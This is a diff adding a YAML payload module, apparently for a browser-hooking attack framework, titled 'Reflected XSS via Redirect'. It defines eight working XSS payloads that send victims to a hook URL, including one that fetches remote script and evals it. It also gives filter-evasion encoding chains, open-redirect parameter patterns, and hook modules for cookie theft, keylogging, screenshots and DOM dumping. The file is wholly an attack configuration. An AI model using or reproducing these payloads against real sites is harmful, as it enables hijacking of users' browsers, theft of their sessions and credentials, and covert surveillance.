@@ -1,0 +1,79 @@
+name: Reflected XSS via Redirect
+description: Reflected XSS payloads that redirect through vulnerable reflect points then load hook
+type: xss_reflected
+version: "1.0"
+
+payload:
+  variants:
+    - name: redirect_script
+      code: '<script>location="{hook_url}"</script>'
+      context: [html_body]
+      stealth: low
+
+    - name: meta_refresh
+      code: '<meta http-equiv="refresh" content="0;url={hook_url}">'
+      context: [html_body]
+      stealth: medium
+
+    - name: img_redirect
+      code: '<img src=x onerror="location.href=''{hook_url}''">'
+      context: [html_body, html_attribute]
+      stealth: medium
+
+    - name: svg_redirect
+      code: '<svg onload="top.location=''{hook_url}''">'
+      context: [html_body]
+      stealth: medium
+
+    - name: form_action_redirect
+      code: '<form action="{hook_url}" id="rdr"><input type="hidden" name="r" value="1"></form><script>document.getElementById("rdr").submit()</script>'
+      context: [html_body]
+      stealth: high
+
+    - name: anchor_click_redirect
+      code: '<a href="{hook_url}" id="rdr"></a><script>document.getElementById("rdr").click()</script>'
+      context: [html_body]
+      stealth: medium
+
+    - name: window_open_redirect
+      code: '<script>w=window.open("{hook_url}","_self")</script>'
+      context: [html_body]
+      stealth: low
+
+    - name: history_replace
+      code: '<script>history.replaceState(null,null,"/");fetch("{hook_url}").then(r=>r.text()).then(eval)</script>'
+      context: [html_body]
+      stealth: high
+
+  encoding_chains:
+    - [plain]
+    - [url_encode]
+    - [double_url_encode]
+    - [html_entities]
+    - [base64, atob_eval]
+    - [unicode_escape]
+
+  redirect_chains:
+    - pattern: "?url={hook_url}"
+    - pattern: "?redirect={hook_url}"
+    - pattern: "?next={hook_url}"
+    - pattern: "?return={hook_url}"
+    - pattern: "?dest={hook_url}"
+    - pattern: "?continue={hook_url}"
+    - pattern: "?rurl={hook_url}"
+    - pattern: "?target={hook_url}"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/keylogger
+
+  delayed_modules:
+    - delay: 30
+      module: spy/screenshot
+    - delay: 120
+      module: recon/dom_dump
+
+  persistence: false
+  evasion: true
